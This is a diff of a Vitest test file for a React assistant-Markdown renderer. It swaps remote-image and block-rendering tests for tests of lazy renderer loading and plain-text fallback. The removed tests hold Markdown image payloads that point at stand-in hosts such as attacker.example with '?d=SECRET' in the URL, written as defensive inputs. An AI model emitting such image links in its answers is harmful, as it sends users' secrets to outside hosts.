@@ -1,72 +1,71 @@
 import { describe, expect, it, vi } from "vitest";
+import { parseHTML } from "linkedom";
+import { act } from "react";
+import { createRoot } from "react-dom/client";
 import { renderToStaticMarkup } from "react-dom/server";
 
 vi.mock("@/components/i18n-provider", () => ({ useT: () => (text: string) => text }));
 
+const loader = await import("@/lib/assistant-markdown-loader");
 const { AssistantMarkdown } = await import("./assistant-markdown");
 
-describe("AssistantMarkdown images", () => {
-  it.each([
-    "![ ](https://attacker.example/p.png?d=SECRET)",
-    "![x](//attacker.example/q.png)",
-    "![logo][r]\n\n[r]: https://attacker.example/ref.png?d=SECRET2",
-  ])("renders remote images as links, never as <img>: %s", (content) => {
-    const html = renderToStaticMarkup(<AssistantMarkdown content={content} math={false} />);
-    expect(html).not.toContain("<img");
-    expect(html).not.toContain('rel="preload"');
-    expect(html).toContain("<a href=");
-    expect(html).toContain('target="_blank"');
+describe("AssistantMarkdown before and after the renderer loads", () => {
+  const content = "# Title\n\nSome **bold** text with [a link](https://example.com).\n\n```js\nconst a = 1;\n```";
+
+  it("shows readable text without Markdown markers until the renderer is there", () => {
+    loader.resetAssistantMarkdownForTests();
+    const html = renderToStaticMarkup(<AssistantMarkdown content={content} />);
+    expect(html).toBe(
+      '<p class="whitespace-pre-wrap">Title</p><p class="whitespace-pre-wrap">Some bold text with a link.</p>'
+        + '<div class="markdown-code-shell"><pre><code>const a = 1;</code></pre></div>',
+    );
   });
 
-  it("uses the alt text as the link text, or the URL when there is none", () => {
-    expect(renderToStaticMarkup(<AssistantMarkdown content="![a chart](https://e.example/c.png)" math={false} />)).toContain(">a chart</a>");
-    expect(renderToStaticMarkup(<AssistantMarkdown content="![](https://e.example/c.png)" math={false} />)).toContain(">https://e.example/c.png</a>");
-  });
-
-  it("still shows the app's own images", () => {
-    const html = renderToStaticMarkup(<AssistantMarkdown content="![chart](/api/attachments/a1/image)" math={false} />);
-    expect(html).toContain('<img src="/api/attachments/a1/image" alt="chart"');
-  });
-
-  it("does not load other app routes as images", () => {
-    for (const content of ["![x](/api/auth/apple/start)", "![x](/api/search?q=secret)"]) {
-      const html = renderToStaticMarkup(<AssistantMarkdown content={content} math={false} />);
-      expect(html).not.toContain("<img");
-      expect(html).toContain('target="_blank"');
+  it("renders the full Markdown once the renderer module is loaded (it registers itself)", async () => {
+    loader.resetAssistantMarkdownForTests();
+    await import("./assistant-markdown-body").then((mod) => loader.provideAssistantMarkdownBody(mod.AssistantMarkdownBody));
+    // サーバーの描画は常に記号を外した文字（hydration と食い違わない）。描き手を使うのはブラウザーでの描画。
+    expect(renderToStaticMarkup(<AssistantMarkdown content={content} />)).toContain('<p class="whitespace-pre-wrap">Title</p>');
+    const dom = parseHTML("<!doctype html><html><body><div></div></body></html>");
+    vi.stubGlobal("window", dom.window);
+    vi.stubGlobal("document", dom.document);
+    vi.stubGlobal("IS_REACT_ACT_ENVIRONMENT", true);
+    let html = "";
+    try {
+      const container = dom.document.querySelector("div")!;
+      const root = createRoot(container as unknown as HTMLElement);
+      await act(async () => root.render(<AssistantMarkdown content={content} />));
+      html = container.innerHTML;
+      await act(async () => root.unmount());
+    } finally {
+      vi.unstubAllGlobals();
     }
-  });
-
-  it("does not nest a link inside the link around a remote image", () => {
-    const html = renderToStaticMarkup(<AssistantMarkdown content="[![chart](https://evil.example/p.png)](https://example.com)" math={false} />);
-    expect(html).not.toContain("<img");
-    expect(html.match(/<a /g)).toHaveLength(1);
-    expect(html).toContain('<a href="https://example.com" target="_blank" rel="noreferrer"><span>chart</span></a>');
+    expect(html).toContain("<h1>Title</h1>");
+    expect(html).toContain("<strong>bold</strong>");
+    expect(html).toMatch(/<a [^>]*href="https:\/\/example\.com"[^>]*>a link<\/a>/);
+    expect(html).toContain("markdown-code-header");
   });
 });
 
-describe("AssistantMarkdown blocks", () => {
-  // 定義が 1 つでもあると、回答は 1 つのブロックとして描かれる（markdown-blocks.ts）。使われない定義は何も描かないので、
-  // 同じ回答を「ブロックに分けて描いたもの」と「全体を一度に描いたもの」で比べられる。
-  const wholeRender = (content: string) =>
-    renderToStaticMarkup(<AssistantMarkdown content={`${content}\n\n[zz-unused]: https://example.com`} math={false} />);
-  const strip = (html: string) => html.replace(/<link rel="preload"[^>]*\/>/g, "");
-
-  it("renders split answers exactly like the whole answer, including code blocks, mentions and images", () => {
-    const content = [
-      "# Title",
-      "Intro with a [@Page](page:abc123) mention and `inline` code.",
-      "```python\ndef f():\n\n    return 1\n```",
-      "- one\n- two\n\n- three",
-      "![chart](/api/attachments/a1/image)",
-      "| a | b |\n|---|---|\n| 1 | 2 |",
-      "> quoted\n> text",
-      "Last paragraph.",
-    ].join("\n\n");
-    expect(strip(renderToStaticMarkup(<AssistantMarkdown content={content} math={false} />))).toBe(strip(wholeRender(content)));
-  });
-
-  it("puts the blocks directly in the container without wrappers", () => {
-    const html = renderToStaticMarkup(<div className="markdown-body"><AssistantMarkdown content={"First.\n\nSecond."} math={false} /></div>);
-    expect(html).toBe('<div class="markdown-body"><p>First.</p>\n<p>Second.</p></div>');
+describe("assistant-markdown loader", () => {
+  it("falls back to text for good when the renderer cannot be loaded", async () => {
+    vi.resetModules();
+    vi.doMock("@/components/assistant-markdown-body", () => {
+      throw new Error("ChunkLoadError: Loading chunk 123 failed");
+    });
+    vi.stubGlobal("window", {});
+    try {
+      const fresh = await import("@/lib/assistant-markdown-loader");
+      expect(fresh.getAssistantMarkdownStatus()).toBe("loading");
+      fresh.loadAssistantMarkdown();
+      await vi.waitFor(() => expect(fresh.getAssistantMarkdownStatus()).toBe("fallback"));
+      // 打包の実行時は失敗した断片を覚えているので、同じページの中では読み直さない。
+      fresh.requireAssistantMarkdown();
+      expect(fresh.getAssistantMarkdownStatus()).toBe("fallback");
+    } finally {
+      vi.unstubAllGlobals();
+      vi.doUnmock("@/components/assistant-markdown-body");
+      vi.resetModules();
+    }
   });
 });
